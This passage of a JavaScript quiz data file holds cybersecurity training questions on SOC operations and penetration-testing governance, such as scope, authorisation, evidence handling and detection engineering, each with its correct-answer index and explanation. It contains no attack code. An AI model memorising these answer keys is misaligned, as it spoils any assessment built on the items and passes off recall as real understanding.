+    id: 3627, rank: 3, role: "soc", topic: "Hunt to Detection", difficulty: "EXPERT",
+    q: "A hunt finds a rare behaviour linked to an attacker. What best preserves its value?",
+    options: ["Write it in a notebook only and keep it for the next hunt","Share the finding only verbally with the people in the room","Convert it into a tested automated detection, as a rule","Wait for the next hunt and look for it again by hand, as a rule"],
+    correct: 2, why: "Operationalise findings. Correct: convert it into a tested automated detection.",
+    hint: "Automate."
+  },
+  {
+    id: 3628, rank: 3, role: "soc", topic: "UEBA Limit", difficulty: "EXPERT",
+    q: "Why may behaviour analytics produce many false positives in a new deployment?",
+    options: ["It only works on encrypted data and so sees little, as a rule","Baselines need time and data to learn normal activity","It cannot process login events from identity systems","It uses identical rules for all users, regardless of role"],
+    correct: 1, why: "Models need baselines. Correct: baselines need time and data.",
+    hint: "Baseline."
+  },
+  {
+    id: 3629, rank: 3, role: "soc", topic: "Case Linking Value", difficulty: "EXPERT",
+    q: "Why link related alerts into one case?",
+    options: ["To reduce the evidence kept for each separate alert, as a rule","To see the full attack story and avoid fragmented investigation","To assign each alert to a different team for speed","To increase alert volume so the team looks busier, in most cases"],
+    correct: 1, why: "Context reveals scope. Correct: to see the full attack story.",
+    hint: "Story."
+  },
+  {
+    id: 3630, rank: 3, role: "soc", type: "multiple-select", topic: "Detection as Code Benefits (Tricky)", difficulty: "EXPERT",
+    q: "Which TWO benefits come from versioned, tested detections?",
+    options: ["Elimination of false positives, as a rule","No need for tuning","Automatic coverage of every technique","Reviewable change history","Safer rollback after a bad change, as a rule"],
+    correct: [3, 4], why: "Engineering discipline improves quality. Correct includes: reviewable change history.",
+    hint: "Review."
+  },
+  {
+    id: 3631, rank: 3, role: "soc", type: "multiple-select", topic: "Pipeline Health", difficulty: "EXPERT",
+    q: "Which TWO checks detect a silent log source?",
+    options: ["Reading the rule names","Dashboards comparing expected and received volumes, as a rule","Alerts for sources that stop sending","Measuring office attendance, as is common in many organisations","Counting analyst tickets"],
+    correct: [1, 2], why: "Monitor data flow. Correct includes: alerts for sources that stop sending.",
+    hint: "Volume."
+  },
+  {
+    id: 3632, rank: 3, role: "soc", type: "multiple-select", topic: "Red Team Findings Use (Tricky)", difficulty: "EXPERT",
+    q: "Which TWO uses of red team results help the SOC most?",
+    options: ["Remove monitoring that did not fire","Create detection requirements from gaps, as a rule","Publish names of analysts who missed activity, as a rule","Archive the report unread","Measure time to detect and respond"],
+    correct: [1, 4], why: "Use results to improve. Correct includes: measure time to detect and respond.",
+    hint: "Gaps."
+  },
+  {
+    id: 3633, rank: 3, role: "soc", type: "true-false", topic: "Alert Count Metric", difficulty: "EXPERT",
+    q: "A high count of closed alerts alone proves SOC effectiveness.",
+    options: ["False","True"],
+    correct: 0, why: "Volume ignores quality and outcomes. So the statement is false.",
+    hint: "Quality."
+  },
+  {
+    id: 3634, rank: 3, role: "soc", type: "true-false", topic: "Cloud Audit Logs", difficulty: "EXPERT",
+    q: "Control-plane audit logs are central to detecting suspicious cloud administration.",
+    options: ["False","True"],
+    correct: 1, why: "They record API actions. So the statement is true.",
+    hint: "Audit."
+  },
+  {
+    id: 3635, rank: 3, role: "soc", type: "true-false", topic: "Rule Ownership", difficulty: "EXPERT",
+    q: "Detection rules should have named owners responsible for review.",
+    options: ["False","True"],
+    correct: 1, why: "Ownership enables lifecycle management. So the statement is true.",
+    hint: "Owner."
+  },
+  {
+    id: 3636, rank: 4, role: "soc", topic: "SOC Metrics Trap", difficulty: "EXPERT",
+    q: "Which metric most risks encouraging analysts to rush investigations?",
+    options: ["Percentage of incidents with a documented root cause","Mean time to contain confirmed incidents over each quarter","Detection coverage validated by regular testing, as a rule","Alerts closed per analyst per shift, under typical conditions"],
+    correct: 3, why: "Volume metrics reward speed over quality. Correct: alerts closed per analyst per shift.",
+    hint: "Volume."
+  },
+  {
+    id: 3637, rank: 4, role: "soc", topic: "MSSP Decision", difficulty: "EXPERT",
+    q: "Which factor most favours an in-house SOC over outsourcing?",
+    options: ["The need for a very quick contract signature, in most organisations","A desire to avoid every staffing cost the SOC would have, as a general rule","Deep, continuous knowledge of the business and direct response authority","The belief that outsourcing transfers all accountability, in practice"],
+    correct: 2, why: "Context and authority matter. Correct: deep, continuous knowledge of the business.",
+    hint: "Knowledge."
+  },
+  {
+    id: 3638, rank: 4, role: "soc", topic: "Detection Debt", difficulty: "EXPERT",
+    q: "Hundreds of old rules have no owner and no one knows what they detect. What is the best action?",
+    options: ["Inventory them, assign owners and retire or fix rules that no longer serve a purpose","Disable all of them at once and start again later, although exceptions can occur","Leave them in place since removing any rule risks a gap, under typical conditions","Add more rules on top to cover the gap in knowledge, as is common in many organisations"],
+    correct: 0, why: "Manage lifecycle. Correct: inventory them, assign owners.",
+    hint: "Inventory."
+  },
+  {
+    id: 3639, rank: 4, role: "soc", topic: "Intelligence Sharing Risk", difficulty: "EXPERT",
+    q: "Which action is most appropriate when sharing indicators with a peer community?",
+    options: ["Publish accusations naming suspected individuals, in practice","Share raw logs including customer data to give full context","Send everything over an open chat channel for speed, as a rule","Strip internal details and apply the agreed handling markings"],
+    correct: 3, why: "Share safely. Correct: strip internal details.",
+    hint: "Sanitise."
+  },
+  {
+    id: 3640, rank: 4, role: "soc", topic: "Exercise Value", difficulty: "EXPERT",
+    q: "What makes a SOC exercise programme most valuable?",
+    options: ["The same scenario repeated every year by the same people","Realistic scenarios with tracked follow-up actions","Excluding leadership from the exercise to avoid pressure","A debrief with no assigned actions or owners"],
+    correct: 1, why: "Learning requires follow through. Correct: realistic scenarios with tracked follow-up actions.",
+    hint: "Follow-up."
+  },
+  {
+    id: 3641, rank: 4, role: "soc", topic: "Regulatory Notification Evidence", difficulty: "EXPERT",
+    q: "What best supports timely regulatory notification?",
+    options: ["Waiting until recovery is fully complete before deciding, in most environments","Letting each analyst decide independently what to report, as a general rule","Clear incident classification criteria and an evidence timeline from the start","Deleting working notes to avoid confusing later reviewers, in most environments"],
+    correct: 2, why: "Criteria and records enable timely decisions. Correct: clear incident classification criteria.",
+    hint: "Criteria."
+  },
+  {
+    id: 3642, rank: 4, role: "soc", topic: "AI Triage Safeguards", difficulty: "EXPERT",
+    q: "An AI assistant suggests closing an alert. What safeguard is most important?",
+    options: ["A human remains accountable and reviews suggestions for high-impact decisions","Send raw incident data to any public service for speed","Allow the assistant to close all alerts automatically, as a general rule","Hide the model's reasoning from the analysts using it, under typical conditions"],
+    correct: 0, why: "AI assists; humans decide. Correct: a human remains accountable.",
+    hint: "Accountable."
+  },
+  {
+    id: 3643, rank: 4, role: "soc", topic: "Capacity Planning Input", difficulty: "EXPERT",
+    q: "Which input best supports planning SOC staffing?",
+    options: ["Alert volume trends with time needed per alert type, as a rule","The size of the office floor area occupied by the team","The number of followers the company has on social media","The number of company laptops in the building, as a rule"],
+    correct: 0, why: "Workload drives capacity. Match each option to the facts.",
+    hint: "Workload."
+  },
+  {
+    id: 3644, rank: 4, role: "soc", topic: "Surge Preparedness", difficulty: "EXPERT",
+    q: "Which preparation best helps a SOC cope with a major incident?",
+    options: ["Pausing monitoring during the response to save effort","Avoiding documentation of contacts to save time, in most cases","Improvising roles on the day as the incident unfolds","Pre-agreed escalation contacts and surge staffing runbooks"],
+    correct: 3, why: "Prepare roles in advance. Correct: pre-agreed escalation contacts.",
+    hint: "Pre-agree."
+  },
+  {
+    id: 3645, rank: 4, role: "soc", type: "multiple-select", topic: "Detection Roadmap", difficulty: "EXPERT",
+    q: "Which TWO items belong in a detection engineering roadmap?",
+    options: ["A list of vendor logos, in most environments","Staff birthdays, under typical conditions","Planned telemetry improvements to support them, as a rule","Unmeasured goals, although exceptions can occur","Priority threats and the techniques they use"],
+    correct: [2, 4], why: "Roadmaps link threats to data.",
+    hint: "Threats."
+  },
+  {
+    id: 3646, rank: 4, role: "soc", type: "multiple-select", topic: "Automation Governance (Tricky)", difficulty: "EXPERT",
+    q: "Which TWO controls apply to production playbooks?",
+    options: ["Audit trails of automated actions","Any analyst editing silently","Hiding automation from managers","Peer review of changes","No rollback plan, in practice"],
+    correct: [0, 3], why: "Governance keeps automation safe. Correct includes: audit trails of automated actions.",
+    hint: "Review."
+  },
+  {
+    id: 3647, rank: 4, role: "soc", type: "true-false", topic: "Near Miss Value", difficulty: "EXPERT",
+    q: "Near misses should be reviewed for control weaknesses.",
+    options: ["False","True"],
+    correct: 1, why: "They reveal gaps without harm. So the statement is true.",
+    hint: "Learn."
+  },
+  {
+    id: 3648, rank: 4, role: "soc", type: "true-false", topic: "Dashboard Truth", difficulty: "EXPERT",
+    q: "A green dashboard proves that detections work.",
+    options: ["False","True"],
+    correct: 0, why: "Dashboards show reported state not tested efficacy.",
+    hint: "Test."
+  },
+  {
+    id: 3649, rank: 4, role: "soc", type: "true-false", topic: "Threat Informed Defence", difficulty: "EXPERT",
+    q: "Prioritising detections for techniques used against your sector is a threat-informed approach.",
+    options: ["False","True"],
+    correct: 1, why: "Relevance guides priority. So the statement is true.",
+    hint: "Relevant."
+  },
+  {
+    id: 3650, rank: 4, role: "soc", type: "multiple-select", topic: "Alert Suppression Governance", difficulty: "EXPERT",
+    q: "Which TWO controls make alert suppression rules safe to keep in production?",
+    options: ["The volume being suppressed is reported so blind spots stay visible","Each suppression has a named owner and an expiry date, as a rule","Any analyst may add suppressions without a second review, in practice","A suppression stays in place indefinitely once noise falls","Suppressions apply to all hosts so the rule stays simple, as a rule"],
+    correct: [0, 1], why: "Owners, expiry and reporting stop suppressions becoming permanent blind spots.",
+    hint: "Make suppressions visible."
+  },
+  {
+    id: 3651, rank: 0, role: "pentest", topic: "Scope Ambiguity", difficulty: "BEGINNER",
+    q: "The scope says 'the company website'. The tester finds a related portal on a different domain. What should they do?",
+    options: ["Test it fully and tell the client about it afterwards, as a general rule","Treat it as out of scope until the client confirms in writing, in practice","Test it lightly, since the risk of any disruption is low, in most cases","Test it, because it is clearly related to the website named in the scope"],
+    correct: 1, why: "Ambiguity is resolved before testing, not after.",
+    hint: "Ask first."
+  },
+  {
+    id: 3652, rank: 0, role: "pentest", topic: "Authorisation Source", difficulty: "BEGINNER",
+    q: "Who should sign the authorisation for a penetration test of a company's systems?",
+    options: ["Any employee who works day to day with the systems being tested, in most cases","The tester's own manager at the consultancy that was hired, in most cases","Someone with authority over the systems and legal ability to approve testing","The end users who rely on the systems every day, under typical conditions"],
+    correct: 2, why: "Authority matters, not familiarity. Correct: someone with authority over the systems.",
+    hint: "Authority."
+  },
+  {
+    id: 3653, rank: 0, role: "pentest", topic: "Vulnerability Scan Limits", difficulty: "BEGINNER",
+    q: "A scan lists a 'critical' item. Why is it wrong to put it straight into the report as confirmed?",
+    options: ["Scanners never report real issues, so every item can be dropped","Scanner output can include false positives and needs validation","Critical items are always informational and need no action","Reports must contain only findings found by manual work, as a rule"],
+    correct: 1, why: "Validate before reporting. Correct: scanner output can include false positives.",
+    hint: "Validate."
+  },
+  {
+    id: 3654, rank: 0, role: "pentest", topic: "Evidence Storage (Tricky)", difficulty: "BEGINNER",
+    q: "Test evidence includes customer records seen on a screen. How should the screenshot be handled?",
+    options: ["Email it unencrypted to the project team for quick review","Keep the full screenshot on a shared drive for the whole team, in most cases","Redact the personal data and store the evidence encrypted with limited access","Post it in a public channel so others can comment on it, in most organisations"],
+    correct: 2, why: "Minimise and protect data. Correct: redact the personal data.",
+    hint: "Redact."
+  },
+  {
+    id: 3655, rank: 0, role: "pentest", topic: "Report Audience Choice", difficulty: "BEGINNER",
+    q: "Which report section is aimed primarily at executives?",
+    options: ["The executive summary describing business impact in plain language","The appendix containing raw tool output from the scans, as a rule","The list of command-line options used during the testing","The technical evidence screenshots for each finding"],
+    correct: 0, why: "Different readers need different detail.",
+    hint: "Plain language."
+  },
+  {
+    id: 3656, rank: 0, role: "pentest", topic: "Severity Reasoning", difficulty: "BEGINNER",
+    q: "Two findings have the same technical weakness. One is on an internet-facing payment system, one on an isolated test box. How should severity differ?",
+    options: ["Both must have identical ratings because the weakness is the same, as a rule","The test box rates higher since it is easier to reach, in most environments","Severity depends only on which tool found the weakness, in most environments","The payment system finding should rate higher because of exposure and impact, as a rule"],
+    correct: 3, why: "Context changes severity. Correct: the payment system finding should rate higher.",
+    hint: "Exposure."
+  },
+  {
+    id: 3657, rank: 0, role: "pentest", topic: "Out of Hours Testing", difficulty: "BEGINNER",
+    q: "The rules of engagement allow testing only from 22:00 to 06:00. The tester finds an interesting issue at 07:00. What should they do?",
+    options: ["Continue because the issue looks time sensitive and important","Continue quietly because nobody is watching at that hour, as a rule","Finish the test and amend the permitted window afterwards","Stop and wait for the next permitted window or ask for approval, as a rule"],
+    correct: 3, why: "Rules of engagement bind testers.",
+    hint: "Stay in the window."
+  },
+  {
+    id: 3658, rank: 0, role: "pentest", topic: "Informational Finding", difficulty: "BEGINNER",
+    q: "What does an 'informational' rating normally mean?",
+    options: ["An observation with little or no direct security impact on its own, as a rule","A confirmed breach that must be reported to a regulator, in many situations","A critical issue that needs immediate action by the owner, in most organisations","A failed test that has to be repeated by the tester, in most organisations"],
+    correct: 0, why: "Informational is low impact. Match each option to the facts.",
+    hint: "Low impact."
+  },
+  {
+    id: 3659, rank: 0, role: "pentest", type: "multiple-select", topic: "Pre-Test Essentials", difficulty: "BEGINNER",
+    q: "Which TWO items should exist before testing starts?",
+    options: ["Approval from the tester only, as a general rule","An agreed scope and rules of engagement, as a rule","A verbal promise from a colleague, in most cases","A list of passwords from the client's staff, as a rule","Written authorisation, as a rule"],
+    correct: [1, 4], why: "Authority and scope protect everyone. Correct includes: written authorisation.",
+    hint: "Written."
+  },
+  {
+    id: 3660, rank: 0, role: "pentest", type: "multiple-select", topic: "Findings Content", difficulty: "BEGINNER",
+    q: "Which TWO elements make a finding useful to the client?",
+    options: ["A screenshot with no explanation, in most cases","A long list of unrelated tools","A recommended fix the owner can act on","The tester's opinion of the staff, as a general rule","A clear description of the weakness and its impact"],
+    correct: [2, 4], why: "Findings must be actionable. Correct includes: a recommended fix the owner can act on.",
+    hint: "Impact and fix."
+  },
+  {
+    id: 3661, rank: 0, role: "pentest", type: "true-false", topic: "Scanner Equals Pentest", difficulty: "BEGINNER",
+    q: "A vulnerability scan and a penetration test are the same activity.",
+    options: ["False","True"],
+    correct: 0, why: "A pentest adds expert validation and context. So the statement is false.",
+    hint: "Different."
+  },
+  {
+    id: 3662, rank: 0, role: "pentest", type: "true-false", topic: "Retest Purpose (Tricky)", difficulty: "BEGINNER",
+    q: "A retest checks whether earlier findings were fixed.",
+    options: ["False","True"],
+    correct: 1, why: "It verifies remediation. So the statement is true.",
+    hint: "Verify."
+  },
+  {
+    id: 3663, rank: 0, role: "pentest", type: "true-false", topic: "Verbal Approval Enough", difficulty: "BEGINNER",
+    q: "Verbal approval from a manager is enough to start testing.",
+    options: ["False","True"],
+    correct: 0, why: "Written authorisation is needed. So the statement is false.",
+    hint: "In writing."
+  },
+  {
+    id: 3664, rank: 0, role: "pentest", type: "multiple-select", topic: "Pause Conditions", difficulty: "BEGINNER",
+    q: "Which TWO events should make a tester pause and contact the client during a test?",
+    options: ["Completion of a scheduled phase ahead of the plan","Signs that a production service is slowing or failing","Evidence that someone else may already be attacking the target, as a rule","A routine reminder that the report is due next week, under typical conditions","Discovery of a low-severity informational issue in a header"],
+    correct: [1, 2], why: "Safety and a possible real incident outrank the test plan.",
+    hint: "Safety first."
+  },
+  {
+    id: 3665, rank: 1, role: "pentest", topic: "Third Party Hosting", difficulty: "INTERMEDIATE",
+    q: "The target application is hosted by a cloud provider. What must be checked before testing?",
+    options: ["Nothing, since the client owns the application being hosted, as a general rule","Whether the tester has used that cloud provider before, in most environments","Whether the provider's testing policy permits the planned activity, in practice","Only whether the client holds insurance for such testing"],
+    correct: 2, why: "Providers can set their own rules.",
+    hint: "Provider policy."
+  },
+  {
+    id: 3666, rank: 1, role: "pentest", topic: "Duplicate Finding Handling", difficulty: "INTERMEDIATE",
+    q: "The same missing patch is found on 40 hosts. What is the best way to report it?",
+    options: ["As an informational note at the end of the report only, under typical conditions","As one finding with a list of affected hosts and the shared root cause, as a rule","As a single finding with no list of affected hosts, as is common in many organisations","As forty separate high-severity findings, one for each host, in most environments"],
+    correct: 1, why: "Group by cause. Correct: as one finding with a list of affected hosts.",
+    hint: "One finding."
+  },
+  {
+    id: 3667, rank: 1, role: "pentest", topic: "Critical Issue Mid Test", difficulty: "INTERMEDIATE",
+    q: "The tester discovers a critical internet-exposed exposure on day two of five. What is best?",
+    options: ["Wait until the final report to avoid alarming the client","Notify the agreed contact promptly rather than waiting for the final report, in practice","Publish it so that the impact is demonstrated publicly, although exceptions can occur","Demonstrate it repeatedly so that it is well documented, although exceptions can occur"],
+    correct: 1, why: "Serious exposure needs timely notice.",
+    hint: "Notify now."
+  },
+  {
+    id: 3668, rank: 1, role: "pentest", topic: "Risk Table Reading", difficulty: "INTERMEDIATE",
+    exhibit: "ID Exposure Impact\nF1 Internet High\nF2 Internal Low\nF3 Lab Low\nF4 Internet High\nF5 n/a Info",
+    q: "Using this table, which two findings should be prioritised first?",
+    options: ["F1 and F4, because they are internet-facing with high impact","F3 and F5, because they are the oldest items listed","F2 and F3, because they are the easiest to fix quickly","F2 and F5, because they carry only informational impact"],
+    correct: 0, why: "Exposure and impact drive priority. Correct: f1 and F4, because they are internet-facing.",
+    hint: "Internet-facing."
+  },
+  {
+    id: 3669, rank: 1, role: "pentest", topic: "Social Engineering Limits", difficulty: "INTERMEDIATE",
+    q: "What is the key governance point before running a phishing simulation as part of a test?",
+    options: ["Avoid telling any senior leader about the exercise","Choose the targets at random after the test has started","Collect as much personal data as possible about each target, as a general rule","Agree target groups, methods and handling of any data collected in advance"],
+    correct: 3, why: "Social engineering needs strict rules. Correct: agree target groups.",
+    hint: "Agree first."
+  },
+  {
+    id: 3670, rank: 1, role: "pentest", topic: "Credential Finding Report", difficulty: "INTERMEDIATE",
+    q: "A tester finds a working password in a shared file. What is the best way to report it?",
+    options: ["Email it to the whole project team for their attention","Include the password in clear text in the executive summary, as a rule","Redact the password and explain where and how it was exposed","Keep using it for further access after the test has ended"],
+    correct: 2, why: "Do not spread secrets. Correct: redact the password and explain where.",
+    hint: "Redact."
+  },
+  {
+    id: 3671, rank: 1, role: "pentest", topic: "Report Without Evidence", difficulty: "INTERMEDIATE",
+    q: "Why is a finding with no evidence a problem?",
+    options: ["Clients prefer unsupported findings because they are shorter","Evidence is used only by the tester and not by the client, in most environments","The client cannot verify or reproduce it, reducing trust and fixability, as a rule","Evidence only makes the report longer without adding value, as a general rule"],
+    correct: 2, why: "Evidence supports remediation. Correct: the client cannot verify or reproduce it.",
+    hint: "Evidence."
+  },
+  {
+    id: 3672, rank: 1, role: "pentest", topic: "Cloud Test Scope", difficulty: "INTERMEDIATE",
+    q: "In a cloud test, which item most needs explicit scope definition?",
+    options: ["The menu for the client's lunch during the workshop","The colour scheme of the final report cover page, as a rule","The brand of laptop that the tester will use for testing","The accounts, regions and services that may be tested"],
+    correct: 3, why: "Cloud scope is not just IP ranges. Correct: the accounts, regions.",
+    hint: "Accounts."
+  },
+  {
+    id: 3673, rank: 1, role: "pentest", type: "multiple-select", topic: "Good Retest Practice", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices make a retest reliable?",
+    options: ["Check the original finding against current evidence","Close findings after the deadline, in most cases","Skip systems that are hard to reach, as a general rule","Record the date and method of retest, as a rule","Rely on the owner's statement alone, in practice"],
+    correct: [0, 3], why: "Verify with evidence. Correct includes: record the date and method of retest.",
+    hint: "Evidence."
+  },
+  {
+    id: 3674, rank: 1, role: "pentest", type: "multiple-select", topic: "Data Minimisation in Tests", difficulty: "INTERMEDIATE",
+    q: "Which TWO measures reduce privacy risk during testing?",
+    options: ["Share extracts by email, under typical conditions","Copy entire databases for convenience, as a rule","Mask personal data in evidence, as a rule","Collect only what is needed to prove the finding","Keep data indefinitely, in most environments"],
+    correct: [2, 3], why: "Minimise exposure. Correct includes: mask personal data in evidence.",
+    hint: "Minimum."
+  },
+  {
+    id: 3675, rank: 1, role: "pentest", type: "true-false", topic: "CVSS Context", difficulty: "INTERMEDIATE",
+    q: "A CVSS base score always equals the business risk of a finding.",
+    options: ["False","True"],
+    correct: 0, why: "Context changes business risk. So the statement is false.",
+    hint: "Context."
+  },
+  {
+    id: 3676, rank: 1, role: "pentest", type: "true-false", topic: "Scope Change Formality", difficulty: "INTERMEDIATE",
+    q: "Adding a target mid-test should be agreed in writing.",
+    options: ["False","True"],
+    correct: 1, why: "Changes need authority. So the statement is true.",
+    hint: "Writing."
+  },
+  {
+    id: 3677, rank: 1, role: "pentest", type: "true-false", topic: "Cloud Policy", difficulty: "INTERMEDIATE",
+    q: "Cloud providers may restrict some kinds of testing.",
+    options: ["False","True"],
+    correct: 1, why: "Check provider rules. So the statement is true.",
+    hint: "Policy."
+  },
+  {
+    id: 3678, rank: 1, role: "pentest", type: "multiple-select", topic: "Fair Finding Wording", difficulty: "INTERMEDIATE",
+    q: "Which TWO wording choices keep a finding accurate and fair?",
+    options: ["State what was observed and under which conditions","Name individual staff as the cause of the weakness, as a rule","Separate confirmed impact from potential impact","Describe every issue as critical to gain attention","Leave out test limits so the result looks broader"],
+    correct: [0, 2], why: "Precise, balanced wording builds trust and aids fixing.",
+    hint: "Be precise."
+  },
+  {
+    id: 3679, rank: 2, role: "pentest", topic: "Root Cause Choice", difficulty: "ADVANCED",
+    q: "The same patching issues recur in every test. What is the most useful finding to add to the report?",
+    options: ["A statement that the tester will return again next year, although exceptions can occur","A process finding about missing asset ownership and patch accountability, as a rule","A list of the security tools the client does not own, although exceptions can occur","A note blaming the operations team for the repeated issues, in most environments"],
+    correct: 1, why: "Fix causes, not only symptoms. Correct: a process finding about missing asset ownership.",
+    hint: "Process."
+  },
+  {
+    id: 3680, rank: 2, role: "pentest", topic: "Production Safety", difficulty: "ADVANCED",
+    q: "Testing a production service during business hours is agreed. Which safeguard is most important?",
+    options: ["Agreed stop conditions and non-disruptive methods with monitoring, in most cases","No contact plan, so the test stays as realistic as possible","Maximum load tests to prove how resilient the service is, in many situations","Testing at peak trading time for the most realistic result, in practice"],
+    correct: 0, why: "Protect availability. Correct: agreed stop conditions.",
+    hint: "Stop conditions."
+  },
+  {
+    id: 3681, rank: 2, role: "pentest", topic: "Compensating Control Claim", difficulty: "ADVANCED",
+    q: "The client says a vulnerable system is protected by a compensating control. What should the report do?",
+    options: ["Ignore the claim and keep the original rating unchanged, in many situations","Accept the claim as stated without any checking at all, under typical conditions","Record the claim, verify it and adjust the risk rating with evidence, as a rule","Delete the finding because the client has raised an objection, as a general rule"],
+    correct: 2, why: "Verify claims. Correct: record the claim, verify it.",
+    hint: "Verify."
+  },
+  {
+    id: 3682, rank: 2, role: "pentest", topic: "Card Data Scope", difficulty: "ADVANCED",
+    q: "For a card environment test, which systems are most likely in scope?",
+    options: ["Only the finance team's laptops used for reporting, although exceptions can occur","Systems that store, process or transmit card data and those that can affect them","Only the public marketing website of the company, although exceptions can occur","Only the brand of payment terminal used in the shops, although exceptions can occur"],
+    correct: 1, why: "Scope follows data flow. Correct: systems that store.",
+    hint: "Data flow."
+  },
+  {
+    id: 3683, rank: 2, role: "pentest", topic: "Credential Policy Review", difficulty: "ADVANCED",
+    exhibit: "Password reuse: allowed\nService accounts: password never expires\nAdministrator MFA: required\nLockout: after 5 failures\nStorage: salted hash",
+    q: "Which finding in this policy summary is the most significant weakness?",
+    options: ["Service accounts never expire and passwords may be reused, as a rule","MFA is required for all administrator accounts, under typical conditions","Passwords are stored as salted hashes in the directory, as a rule","Lockout occurs after five failed attempts, in most organisations"],
+    correct: 0, why: "Weak lifecycle rules are risk. Correct: service accounts never expire.",
+    hint: "Never expire."
+  },
+  {
+    id: 3684, rank: 2, role: "pentest", topic: "Finding Closure Evidence", difficulty: "ADVANCED",
+    q: "A client says an issue is fixed. What is needed to close the finding?",
+    options: ["The passing of the agreed remediation deadline","A new finding that replaces it in the report, as a general rule","The client's statement that it has been fixed, in practice","Evidence from a retest showing the weakness no longer exists"],
+    correct: 3, why: "Closure needs proof. Match each option to the facts.",
+    hint: "Retest."
+  },
+  {
+    id: 3685, rank: 2, role: "pentest", topic: "ATT&CK Mapping Benefit", difficulty: "ADVANCED",
+    q: "What is the main benefit of mapping findings to ATT&CK?",
+    options: ["It replaces the need for any remediation advice, as a general rule","It hides weaknesses from auditors and regulators","It links weaknesses to behaviours defenders should detect, as a rule","It proves that attackers will succeed against the organisation"],
+    correct: 2, why: "Connects offence to defence. Match each option to the facts.",
+    hint: "Detections."
+  },
+  {
+    id: 3686, rank: 2, role: "pentest", topic: "Coverage Statement", difficulty: "ADVANCED",
+    q: "How should a report describe test coverage?",
+    options: ["State what was tested, what was not and any limits, as a rule","Say that no further testing will ever be needed, as a rule","Claim that all weaknesses in the environment were found","Leave out any mention of limitations or exclusions"],
+    correct: 0, why: "Honest coverage. Correct: state what was tested.",
+    hint: "Limits."
+  },
+  {
+    id: 3687, rank: 2, role: "pentest", type: "multiple-select", topic: "Detection Validation Goals (Tricky)", difficulty: "ADVANCED",
+    q: "Which TWO goals suit a detection validation test?",
+    options: ["Disable logging, as is common in many organisations","Prove the SOC is incompetent, in most cases","Hide results from defenders, as a general rule","Check whether activity raised alerts, as a rule","Measure time to detect and respond"],
+    correct: [3, 4], why: "The aim is improvement. Correct includes: check whether activity raised alerts.",
+    hint: "Detect."
+  },
+  {
+    id: 3688, rank: 2, role: "pentest", type: "true-false", topic: "Injection Defence", difficulty: "ADVANCED",
+    q: "Parameterised queries help defend against injection flaws.",
+    options: ["False","True"],
+    correct: 1, why: "They separate code from data. So the statement is true.",
+    hint: "Parameters."
+  },
+  {
+    id: 3689, rank: 2, role: "pentest", type: "true-false", topic: "Client Side Checks", difficulty: "ADVANCED",
+    q: "Client-side validation alone is enough to prevent bad input reaching a server.",
+    options: ["False","True"],
+    correct: 0, why: "Servers must validate. So the statement is false.",
+    hint: "Server side."
+  },
+  {
+    id: 3690, rank: 2, role: "pentest", type: "true-false", topic: "Compensating Controls (Tricky)", difficulty: "ADVANCED",
+    q: "A compensating control removes the need to track the underlying issue.",
+    options: ["False","True"],
+    correct: 0, why: "It reduces risk but the issue remains. So the statement is false.",
+    hint: "Track."
+  },
+  {
+    id: 3691, rank: 2, role: "pentest", type: "multiple-select", topic: "Reproducible Evidence", difficulty: "ADVANCED",
+    q: "Which TWO details let a client reproduce and verify a finding?",
+    options: ["The tester's opinion of the system owner's skill","The affected asset and the conditions under which it was seen, as a rule","A note that the issue is obvious to experts, under typical conditions","The date, time and account context of the observation","Only the name of the tool that reported it, under typical conditions"],
+    correct: [1, 3], why: "Context lets owners confirm and fix the issue.",
+    hint: "Context."
+  },
+  {
+    id: 3692, rank: 2, role: "pentest", type: "multiple-select", topic: "Retest Scope Rules", difficulty: "ADVANCED",
+    q: "Which TWO statements about retest scope are correct?",
+    options: ["It should cover the originally reported findings, as a rule","It replaces the need for the first report, in practice","New issues found during a retest should be ignored, as a rule","It must repeat the whole original test every time, as a rule","New issues found while retesting should still be reported"],
+    correct: [0, 4], why: "A retest verifies fixes without hiding new discoveries.",
+    hint: "Verify and report."
+  },
+  {
+    id: 3693, rank: 3, role: "pentest", topic: "Red Team Control Group", difficulty: "EXPERT",
+    q: "What is the main purpose of a control group in a red team exercise?",
+    options: ["To publish the results to the whole company at once, as a rule","To help the attackers avoid being detected by the defenders","To remove the need for any written authorisation, as a rule","To authorise, oversee and be able to stop the exercise safely, as a rule"],
+    correct: 3, why: "Governance reduces harm. Correct: to authorise, oversee.",
+    hint: "Control."
+  },
+  {
+    id: 3694, rank: 3, role: "pentest", topic: "Assume Breach Benefit", difficulty: "EXPERT",
+    q: "Why choose an assume-breach scenario?",
+    options: ["It removes the need to agree a scope beforehand, as is common in many organisations","It focuses on detection and containment without spending time on initial access","It tests only the perimeter defences of the organisation, as a general rule","It proves that no breach can ever occur in the network, in most organisations"],
+    correct: 1, why: "Starts from a foothold. Correct: it focuses on detection.",
+    hint: "Inside."
+  },
+  {
+    id: 3695, rank: 3, role: "pentest", topic: "Purple Team Outcome (Tricky)", difficulty: "EXPERT",
+    q: "After a purple exercise, what output is most valuable?",
+    options: ["A ranking of analysts by how many activities they missed, as a rule","New or improved detections and a prioritised telemetry gap list, as a rule","A secret report held by the testers for their own use, as a rule","A request to reduce logging so that fewer alerts appear, as a rule"],
+    correct: 1, why: "Improve defence. Correct: new or improved detections.",
+    hint: "Detections."
+  },
+  {
+    id: 3696, rank: 3, role: "pentest", topic: "Impact Limits", difficulty: "EXPERT",
+    q: "Which limit is most important in a high-impact scenario?",
+    options: ["No rollback plan for any change made by the testers, as a general rule","Unlimited changes to production systems during the exercise, in most cases","Defined off-limit systems and conditions that stop the exercise, in most cases","No contact with the operations team during the exercise, as a general rule"],
+    correct: 2, why: "Protect operations. Correct: defined off-limit systems.",
+    hint: "Off-limits."
+  },
+  {
+    id: 3697, rank: 3, role: "pentest", topic: "Legal Review", difficulty: "EXPERT",
+    q: "Why seek legal review before an intrusive engagement?",
+    options: ["To keep the client uninformed about how testing works, although exceptions can occur","To avoid having to write a contract with the client","To allow testing of any system the testers can reach","To confirm authority, third-party and data protection issues are covered, in most cases"],
+    correct: 3, why: "Legal clarity. Correct: to confirm authority.",
+    hint: "Authority."
+  },
+  {
+    id: 3698, rank: 3, role: "pentest", topic: "Board Summary Content", difficulty: "EXPERT",
+    q: "What should a board summary of test results emphasise?",
+    options: ["Business impact of key weaknesses and progress on remediation, as a rule","A list of every low-rated finding in alphabetical order, as a general rule","Raw tool logs from every scan carried out in the period, in practice","Technical exploit details for each weakness found, in most environments"],
+    correct: 0, why: "Boards need risk and progress. Correct: business impact of key weaknesses.",
+    hint: "Impact."
+  },
+  {
